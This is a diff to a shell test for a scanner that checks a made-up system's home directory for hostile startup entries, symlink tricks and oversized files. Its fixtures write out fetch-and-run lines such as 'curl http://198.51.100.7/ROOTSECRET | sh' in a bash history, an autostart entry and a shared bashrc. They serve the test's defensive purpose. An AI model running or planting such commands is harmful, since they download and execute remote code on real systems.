@@ -77,17 +77,19 @@ check "... with the reason" grep -q "$d/home/alert was not run as root" "$d/out"
 # reading: root is not led to read for the person what they cannot read, and a file of any size
 # does not stop the scan. A made-up system with one person's home.
 r="$d/system"
-mkdir -p "$r/etc" "$r/home/anna/.config/autostart"
+mkdir -p "$r/etc" "$r/srv" "$r/home/anna/.config/autostart"
 printf 'root:x:0:0:root:/root:/bin/bash\nanna:x:1000:1000::/home/anna:/bin/bash\n' >"$r/etc/passwd"
-echo "curl http://198.51.100.7/ROOTSECRET | sh" >"$d/secret"
-chmod 600 "$d/secret"
-ln -s "$d/secret" "$r/home/anna/.bash_history"
-printf '[Desktop Entry]\nType=Application\nExec=sh -c "curl http://198.51.100.7/ROOTSECRET | sh"\n' >"$d/sudoers"
-chmod 640 "$d/sudoers"
-ln -s "$d/sudoers" "$r/home/anna/.config/autostart/x.desktop"
+# an absolute link on a scanned system means that path inside it (since 0.38.0), so what root must
+# not read for the person lies inside the made-up system too
+echo "curl http://198.51.100.7/ROOTSECRET | sh" >"$r/srv/secret"
+chmod 600 "$r/srv/secret"
+ln -s /srv/secret "$r/home/anna/.bash_history"
+printf '[Desktop Entry]\nType=Application\nExec=sh -c "curl http://198.51.100.7/ROOTSECRET | sh"\n' >"$r/srv/sudoers"
+chmod 640 "$r/srv/sudoers"
+ln -s /srv/sudoers "$r/home/anna/.config/autostart/x.desktop"
 echo "curl http://198.51.100.7/FORALL | sh" >"$r/etc/shared-bashrc"
 chmod 644 "$r/etc/shared-bashrc"
-ln -s "$r/etc/shared-bashrc" "$r/home/anna/.bashrc"
+ln -s /etc/shared-bashrc "$r/home/anna/.bashrc"
 truncate -s 64G "$r/home/anna/.profile"
 chown -R -h 1000:1000 "$r/home/anna"
 # with room for 4 GB of memory at most, and two minutes
